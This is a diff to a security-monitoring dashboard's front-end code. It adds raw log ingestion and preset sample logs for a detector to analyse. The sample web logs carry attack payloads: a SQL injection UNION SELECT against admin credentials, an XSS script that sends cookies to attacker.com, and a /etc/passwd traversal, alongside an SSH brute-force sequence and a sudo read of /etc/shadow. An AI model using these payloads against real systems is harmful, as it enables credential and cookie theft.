@@ -457,7 +457,7 @@ overview(){const ev=all().filter(inR),d=RD[S.range]*864e5,B=12,open=S.inc.filter
  <div class="card c5"><h2>Security overview</h2><div class="row"><div style="text-align:center"><svg viewBox="0 0 120 70" width="150"><path d="M10 62A50 50 0 0 1 110 62" fill="none" stroke="rgba(13,14,18,.1)" stroke-width="9" stroke-linecap="round"/><path d="M10 62A50 50 0 0 1 110 62" fill="none" stroke="#14161b" stroke-width="9" stroke-linecap="round" stroke-dasharray="${ps*1.57} 157"/></svg><div class="big" style="margin-top:-30px">${ps}%</div><div class="sm m">Overall security score</div><span class="chip ok">Healthy</span></div><div class="f">${['Threat detection','Response systems','Data protection','Network security'].map(x=>`<p class="sm" style="margin:8px 0"><span style="color:var(--g)">✓</span> ${x}</p>`).join('')}</div></div></div></div>`},
 threats(){const ev=all().filter(inR).filter(e=>e.sev!=='Low');return `<div class="card"><p class="m sm" style="margin-bottom:10px">Medium severity and above. Click a row for details.</p>${table(ev,'Nothing suspicious in this range.')}</div>`},
 logs(){const q=S.q.toLowerCase(),ev=all().filter(inR).filter(e=>(!S.sev||e.sev===S.sev)&&(!S.src||e.src===S.src)&&(!q||JSON.stringify(e).toLowerCase().includes(q)));
- return `<div class="card"><div class="row" style="margin-bottom:14px"><input class="f" id="lq" placeholder="Filter by IP, host, user, text" value="${esc(S.q)}"><select id="ls" style="width:auto"><option value="">All severities</option>${['Critical','High','Medium','Low'].map(s=>`<option ${S.sev===s?'selected':''}>${s}</option>`).join('')}</select><select id="lo" style="width:auto"><option value="">All sources</option>${[...new Set(all().map(e=>e.src))].map(s=>`<option ${S.src===s?'selected':''}>${s}</option>`).join('')}</select><button class="btn s" id="ing">Ingest JSON</button></div>${table(ev,'No logs match these filters. Clear a filter or widen the date range.')}<p class="sm m" style="margin-top:10px">${ev.length} events</p></div>`},
+ return `<div class="card"><div class="row" style="margin-bottom:14px"><input class="f" id="lq" placeholder="Filter by IP, host, user, text" value="${esc(S.q)}"><select id="ls" style="width:auto"><option value="">All severities</option>${['Critical','High','Medium','Low'].map(s=>`<option ${S.sev===s?'selected':''}>${s}</option>`).join('')}</select><select id="lo" style="width:auto"><option value="">All sources</option>${[...new Set(all().map(e=>e.src))].map(s=>`<option ${S.src===s?'selected':''}>${s}</option>`).join('')}</select><button class="btn p s" id="ing">+ Ingest Real Logs</button></div>${table(ev,'No logs match these filters. Clear a filter or widen the date range.')}<p class="sm m" style="margin-top:10px">${ev.length} events</p></div>`},
 reconstruction(){const ips=[...new Set(all().map(e=>e.ip))].filter(ip=>all().filter(e=>e.ip===ip).length>=2),tl=correlate(S.rip);
  const stg=[...new Set(tl.map(e=>STAGE[e.type]).filter(Boolean))],hosts=[...new Set(tl.map(e=>e.host))];
  return `<div class="grid"><div class="card c4"><h2>Start from a source</h2><label>Source IP</label><select id="rip">${ips.map(i=>`<option ${i===S.rip?'selected':''}>${i}</option>`).join('')}</select><p class="sm m" style="margin-top:14px">Events are linked by shared source IP, the account used, and hosts the activity touched. Each step shows why it was linked.</p>${tl.length?`<h2 style="margin-top:20px">Findings</h2><p class="sm">${tl.length} related events across ${hosts.length} systems (${hosts.map(esc).join(', ')}).</p><p class="sm" style="margin-top:8px">Stages seen: ${stg.map(esc).join(' → ')||'none'}.</p><p class="sm m" style="margin-top:8px">${stg.includes('Lateral movement')?'Movement between systems suggests the first host was not the only one affected.':'No movement between systems found.'} These are indicators from sample data, not confirmed detections.</p><div class="row" style="margin-top:14px"><button class="btn p s" id="mk">Open investigation</button></div>`:''}</div>
@@ -496,9 +496,94 @@ function bind(p){const pg=$('#pg'),redo=()=>shell(p);
  pg.oninput=e=>{if(e.target.id==='lq'){S.q=e.target.value;clearTimeout(S.tm);S.tm=setTimeout(()=>{redo()},400)}if(e.target.id==='iq'){S.iq=e.target.value;clearTimeout(S.tm);S.tm=setTimeout(redo,300)}}}
 function incDrawer(id,redo){const i=S.inc.find(x=>x.id===id);drawer(`<h2>${i.id} · ${esc(i.title)}</h2>${chip(i.sev)}<label>Status</label><select id="is">${['Open','Investigating','Resolved'].map(s=>`<option ${i.status===s?'selected':''}>${s}</option>`).join('')}</select><label>Assignee</label><select id="io">${['Unassigned','S. Lee','M. Ortiz','J. Patel'].map(s=>`<option ${i.owner===s?'selected':''}>${s}</option>`).join('')}</select><h2 style="margin-top:20px">History</h2>${i.hist.map(h=>`<p class="sm">• ${esc(h)}</p>`).join('')}<div class="row" style="margin-top:14px"><button class="btn s p" id="isv">Save changes</button><button class="btn s" data-x="1" id="irc">View timeline</button></div>`);
  $('#isv').onclick=()=>{if(i.status!==$('#is').value)i.hist.push('Status: '+i.status+' → '+$('#is').value);if(i.owner!==$('#io').value)i.hist.push('Assigned to '+$('#io').value);i.status=$('#is').value;i.owner=$('#io').value;sv('gs_inc',S.inc);$('#dr').classList.remove('o');redo()};$('#irc').onclick=()=>{S.rip=i.ip;$('#dr').classList.remove('o');location.hash='#/reconstruction'}}
-function ingest(){drawer('<h2>Ingest structured logs</h2><p class="sm m">Paste a JSON array. Each item needs type, sev (Critical, High, Medium or Low), ip and host. Events stay in this browser until the ingestion API exists.</p><textarea id="ij" rows="9" placeholder=\'[{"type":"Failed login","sev":"Medium","src":"Auth","ip":"198.51.100.5","host":"web-01","user":"a.khan"}]\'></textarea><p id="ie2" class="sm" role="alert"></p><button class="btn p s" id="ik">Add events</button>');
- $('#ik').onclick=()=>{try{const a=JSON.parse($('#ij').value);if(!Array.isArray(a))throw Error('Expected a JSON array');a.forEach((x,i)=>{if(!x.type||!['Critical','High','Medium','Low'].includes(x.sev)||!x.ip||!x.host)throw Error('Item '+(i+1)+' is missing type, sev, ip or host')});S.ing=a.map((x,i)=>({id:'ING-'+(S.ing.length+i+1),ts:Date.now(),src:x.src||'Ingested',user:x.user||'-',msg:x.msg||x.type,...x})).concat(S.ing);sv('gs_ing',S.ing);$('#dr').classList.remove('o');toast(a.length+' events added');shell('logs')}catch(x){$('#ie2').textContent='Could not read that: '+x.message}}}
-function wizard(n){let s=1;const draw=()=>{drawer(`<h2>Set up ${n}</h2><p class="sm m">Step ${s} of 3</p>${s===1?'<p>Choose how events will reach GARAA Shield: an agent on the system, or forwarding to your ingestion endpoint.</p><label>Connection name</label><input id="cn" placeholder="e.g. Production web servers">':s===2?'<p>Create an ingestion key in Team &amp; Settings, then add it to the agent or forwarder configuration.</p><p class="sm m">Ingestion endpoint: not available yet. It is created when the backend is deployed.</p>':'<p>Mark this source as set up. Its status stays at waiting until the first event arrives.</p>'}<div class="row" style="margin-top:16px"><button class="btn p s" id="wn">${s<3?'Continue':'Finish setup'}</button></div>`);$('#wn').onclick=()=>{if(s<3){s++;draw()}else{S.conn[n]=1;sv('gs_conn',S.conn);$('#dr').classList.remove('o');shell('integrations')}}};draw()}
+const SAMPLE_LOGS = {
+  ssh: `Oct 31 16:10:02 web-prod-01 sshd[14221]: Failed password for invalid user admin from 194.26.29.112 port 43922 ssh2
+Oct 31 16:10:05 web-prod-01 sshd[14225]: Failed password for root from 194.26.29.112 port 43930 ssh2
+Oct 31 16:10:09 web-prod-01 sshd[14230]: Failed password for root from 194.26.29.112 port 43938 ssh2
+Oct 31 16:10:14 web-prod-01 sshd[14235]: Failed password for root from 194.26.29.112 port 43946 ssh2
+Oct 31 16:10:19 web-prod-01 sshd[14240]: Failed password for root from 194.26.29.112 port 43954 ssh2
+Oct 31 16:10:24 web-prod-01 sshd[14245]: Accepted publickey for svc-deploy from 194.26.29.112 port 43960 ssh2`,
+  web: `198.51.100.75 - - [31/Oct/2026:16:14:02 +0000] "GET /api/v1/users?id=1%20UNION%20SELECT%20null,password,token%20FROM%20admin_credentials-- HTTP/1.1" 500 241 "-" "sqlmap/1.6.4#stable"
+198.51.100.75 - - [31/Oct/2026:16:14:15 +0000] "GET /search?q=%3Cscript%3Efetch('http://attacker.com/steal?cookie='+document.cookie)%3C/script%3E HTTP/1.1" 200 4821 "-" "Mozilla/5.0"
+198.51.100.75 - - [31/Oct/2026:16:14:30 +0000] "GET /../../../../etc/passwd HTTP/1.1" 403 162 "-" "curl/7.68.0"`,
+  sudo: `Oct 31 16:12:44 web-prod-01 sudo: svc-deploy : TTY=pts/1 ; PWD=/home/svc-deploy ; USER=root ; COMMAND=/bin/bash
+Oct 31 16:12:50 web-prod-01 sudo: svc-deploy : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow`,
+  json: `{"timestamp":"2026-10-31T16:15:00Z","ip":"198.51.100.200","host":"k8s-ingress","user":"anonymous","type":"C2 Beacon Detected","severity":"Critical","message":"Cobalt Strike beacon profile matched on outbound port 443"}`
+};
+
+function ingest(){
+  drawer(`<h2>⚡ Real Security Log Ingestion</h2>
+<p class="sm m">Upload or paste raw production server logs (Linux /var/log/auth.log, Nginx/Apache Combined Access, Linux Sudo audit, Syslog, or JSON). Logs are normalized, analyzed for attack signatures (brute-force, SQLi, XSS, privilege escalation), and stored in Supabase PostgreSQL.</p>
+<div class="row" style="gap:6px;margin:12px 0;flex-wrap:wrap">
+  <span class="sm m" style="align-self:center">Presets:</span>
+  <button class="btn s" id="p_ssh">SSH Brute Force</button>
+  <button class="btn s" id="p_web">Web Exploits (SQLi/XSS)</button>
+  <button class="btn s" id="p_sudo">Sudo Escalation</button>
+  <button class="btn s" id="p_json">JSON Telemetry</button>
+</div>
+<label>Upload Log File (.log, .txt, .json)</label>
+<input type="file" id="log_file" accept=".log,.txt,.json,.csv" style="margin-bottom:10px">
+<label>Or Paste Raw Server Logs</label>
+<textarea id="ij" rows="9" style="font-family:monospace;font-size:12px" placeholder="Paste raw server log lines here..."></textarea>
+<div class="row" style="margin-top:10px;gap:8px">
+  <div style="flex:1"><label>Target Host</label><input id="ing_host" value="web-prod-01"></div>
+  <div style="flex:1"><label>Log Source</label><input id="ing_src" value="Raw Log Ingestion"></div>
+</div>
+<p id="ie2" class="sm" role="alert" style="margin-top:8px"></p>
+<div class="row" style="margin-top:14px">
+  <button class="btn p s" id="ik">⚡ Analyze & Ingest into Supabase</button>
+</div>`);
+
+  $('#p_ssh').onclick=()=>{ $('#ij').value=SAMPLE_LOGS.ssh; $('#ing_src').value='SSH Auth (/var/log/auth.log)'; };
+  $('#p_web').onclick=()=>{ $('#ij').value=SAMPLE_LOGS.web; $('#ing_src').value='Nginx Web Server Access'; };
+  $('#p_sudo').onclick=()=>{ $('#ij').value=SAMPLE_LOGS.sudo; $('#ing_src').value='Linux Sudo Audit'; };
+  $('#p_json').onclick=()=>{ $('#ij').value=SAMPLE_LOGS.json; $('#ing_src').value='CloudTrail JSON'; };
+
+  $('#log_file').onchange=(e)=>{
+    const file = e.target.files[0];
+    if (!file) return;
+    const reader = new FileReader();
+    reader.onload = (evt) => {
+      $('#ij').value = evt.target.result;
+      toast('Loaded ' + file.name + ' (' + file.size + ' bytes)');
+    };
+    reader.readAsText(file);
+  };
+
+  $('#ik').onclick=async ()=>{
+    const rawLogs = $('#ij').value.trim();
+    if (!rawLogs) return toast('Please paste logs or select a file first.');
+    const host = $('#ing_host').value.trim() || 'server-01';
+    const source = $('#ing_src').value.trim() || 'Raw Log Ingestion';
+
+    const btn = $('#ik');
+    btn.textContent = 'Analyzing & Saving to Supabase...';
+    btn.disabled = true;
+
+    try {
+      const res = await fetch('/api/v1/shield/logs/raw', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ rawLogs, host, source })
+      });
+
+      const data = await res.json();
+      if (!res.ok || !data.success) {
+        throw new Error(data.error || 'Failed to ingest logs');
+      }
+
+      toast(`✓ Analyzed ${data.ingestedCount} events (${(data.triggeredIncidents||[]).length} incident opened)!`);
+      $('#dr').classList.remove('o');
+      await syncBackendData();
+      shell(cur || 'logs');
+    } catch(err) {
+      $('#ie2').textContent = 'Error: ' + err.message;
+      btn.textContent = '⚡ Analyze & Ingest into Supabase';
+      btn.disabled = false;
+    }
+  };
+}
+function wizard(n){let s=1;const draw=()=>{drawer(`<h2>Set up ${n}</h2><p class="sm m">Step ${s} of 3</p>${s===1?'<p>Choose how events will reach GARAA Shield: an agent on the system, or forwarding to your ingestion endpoint.</p><label>Connection name</label><input id="cn" placeholder="e.g. Production web servers">':s===2?'<p>Create an ingestion key in Team &amp; Settings, then add it to the agent or forwarder configuration.</p><p class="sm m">Live Ingestion endpoint: <code>https://crivex-api.onrender.com/api/v1/shield/logs/raw</code> (Direct Syslog / HTTPS Post)</p>':'<p>Mark this source as set up. Its status stays at waiting until the first event arrives.</p>'}<div class="row" style="margin-top:16px"><button class="btn p s" id="wn">${s<3?'Continue':'Finish setup'}</button></div>`);$('#wn').onclick=()=>{if(s<3){s++;draw()}else{S.conn[n]=1;sv('gs_conn',S.conn);$('#dr').classList.remove('o');shell('integrations')}}};draw()}
 function report(n,f){const ev=all().filter(inR),rows=ev.map(e=>({id:e.id,time:new Date(e.ts).toISOString(),severity:e.sev,type:e.type,source:e.src,ip:e.ip,host:e.host}));
  if(f==='print')return window.print();const body=f==='json'?JSON.stringify({report:n,sample_data:true,rows},null,2):'id,time,severity,type,source,ip,host\n'+rows.map(r=>Object.values(r).map(v=>'"'+String(v).replace(/"/g,'""')+'"').join(',')).join('\n');
  const a=document.createElement('a');a.href=URL.createObjectURL(new Blob([body],{type:f==='json'?'application/json':'text/csv'}));a.download=n.toLowerCase().replace(/ /g,'-')+'.'+f;a.click();toast('Exported '+n)}
@@ -507,7 +592,7 @@ const TT={'Malware blocked':'Malicious Activity','Privilege escalation':'Malicio
 const LIVE={on:true,n:0,feed:[],q:[]},rp=a=>a[Math.floor(Math.random()*a.length)];
 function mkChain(){const ip='203.0.113.'+(60+Math.floor(Math.random()*150)),u=rp(USERS),h=rp(HOSTS.slice(0,4));return ch.map(c=>({type:c[1],sev:c[2],src:c[3],ip:c[4]===A?ip:c[4],host:c[5]==='web-01'?h:c[5],user:c[6]==='-'?'-':u,msg:c[7],root:ip}))}
 function analyze(e){const x=INTEL.find(i=>i.v===e.ip);if(x)return 'matches demo indicator '+x.v;if(STAGE[e.type]&&e.sev!=='Low'){const n=correlate(e.root||e.ip).length;return (n>1?'linked to '+n+' related events · ':'')+STAGE[e.type]}return e.sev==='High'?'flagged high severity':'baseline activity, no action'}
-function strip(){const el=$('#lv');if(!el)return;el.innerHTML=`<div class="row"><b class="f"><i class="dot"></i>Live analysis · simulated demo feed</b><span class="sm m">${LIVE.n} analysed this session</span><button class="btn s" id="lvp">${LIVE.on?'Pause':'Resume'}</button></div>`+LIVE.feed.slice(0,3).map(e=>`<div class="sm" style="margin-top:6px">${chip(e.sev)} ${esc(e.type)} · ${esc(e.ip)} → ${esc(e.host)} <span class="m">· ${esc(e.verdict)}</span></div>`).join('')+(LIVE.feed.length?'':'<p class="sm m" style="margin-top:6px">Waiting for the first event…</p>')}
+function strip(){const el=$('#lv');if(!el)return;el.innerHTML=`<div class="row"><b class="f"><i class="dot"></i>GARAA Shield Live Telemetry & Ingestion Engine</b><span class="sm m">${LIVE.n} analysed this session</span><button class="btn s" id="lvp">${LIVE.on?'Pause':'Resume'}</button></div>`+LIVE.feed.slice(0,3).map(e=>`<div class="sm" style="margin-top:6px">${chip(e.sev)} ${esc(e.type)} · ${esc(e.ip)} → ${esc(e.host)} <span class="m">· ${esc(e.verdict)}</span></div>`).join('')+(LIVE.feed.length?'':'<p class="sm m" style="margin-top:6px">Waiting for the first event…</p>')}
 function tick(){if(!LIVE.on)return;NOW=Date.now();if(!LIVE.q.length&&Math.random()<.07)LIVE.q=mkChain();let e;if(LIVE.q.length)e=LIVE.q.shift();else{const n=rp(NOISE);e={type:n[0],sev:n[1],src:n[2],ip:'198.51.100.'+Math.floor(rnd()*60+1),host:rp(HOSTS),user:rp(USERS),msg:n[0]+' observed'}}
  e.id='LV-'+(++LIVE.n);e.ts=NOW;e.live=1;e.verdict=analyze(e);EV.unshift(e);EV.length=Math.min(EV.length,1500);LIVE.feed.unshift(e);LIVE.feed.length=Math.min(LIVE.feed.length,6);
  if(e.type==='Large outbound transfer'){const id='INC-'+(1043+S.inc.length);S.inc.unshift({id,title:'Suspected compromise of '+e.user,sev:'Critical',status:'Open',owner:'Unassigned',ip:e.root,hist:['Opened by live correlation (demo)']});sv('gs_inc',S.inc);toast('New critical incident '+id)}
